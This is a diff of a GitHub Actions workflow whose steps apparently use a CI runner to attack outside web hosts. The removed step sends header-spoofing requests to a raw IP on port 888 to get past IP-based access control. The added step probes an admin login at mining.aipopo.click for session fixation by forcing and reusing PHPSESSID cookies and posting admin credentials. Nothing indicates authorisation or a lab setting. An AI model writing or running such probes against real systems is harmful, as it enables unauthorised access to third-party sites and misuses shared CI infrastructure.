@@ -5,15 +5,16 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: p888
+      - name: sid
         run: |
           python3 - <<'PY'
-          import http.client
-          IP='134.122.128.29'
-          hs=[{'X-Forwarded-For':'127.0.0.1'},{'X-Real-IP':'127.0.0.1'},{'Client-IP':'127.0.0.1'},{'True-Client-IP':'127.0.0.1'},{'CF-Connecting-IP':'127.0.0.1'},{'X-Forwarded-For':'127.0.0.1','Host':'localhost'},{'X-Forwarded-For':'8.8.8.8'}]
-          for h in hs:
-              try:
-                  hh={'Host':'134.122.128.29'}; hh.update(h)
-                  c=http.client.HTTPConnection(IP,888,timeout=5); c.request('GET','/',headers=hh); r=c.getresponse(); d=r.read(300).decode(errors='replace'); print('H888',h,r.status,len(d),r.getheader('location',''),d[:80].replace('\n',' '),flush=True); c.close()
-              except Exception as e: print('H888',h,'ERR',str(e)[:80],flush=True)
+          import requests
+          B='https://mining.aipopo.click/admin/login.php'; fixed='fixedtest1234567890'
+          r=requests.get(B,headers={'Cookie':'PHPSESSID='+fixed},allow_redirects=False,timeout=10)
+          print('GETCOOKIE',r.status_code,r.headers.get('set-cookie'),flush=True)
+          r=requests.get(B,allow_redirects=False,timeout=10)
+          print('NEW',r.status_code,r.headers.get('set-cookie'),flush=True)
+          sid=r.headers.get('set-cookie','').split('PHPSESSID=')[1].split(';')[0] if 'PHPSESSID=' in r.headers.get('set-cookie','') else ''
+          r2=requests.post(B,data={'username':'admin','password':'x'},headers={'Cookie':'PHPSESSID='+sid},allow_redirects=False,timeout=10)
+          print('REUSE',sid,r2.status_code,r2.headers.get('set-cookie'),flush=True)
           PY
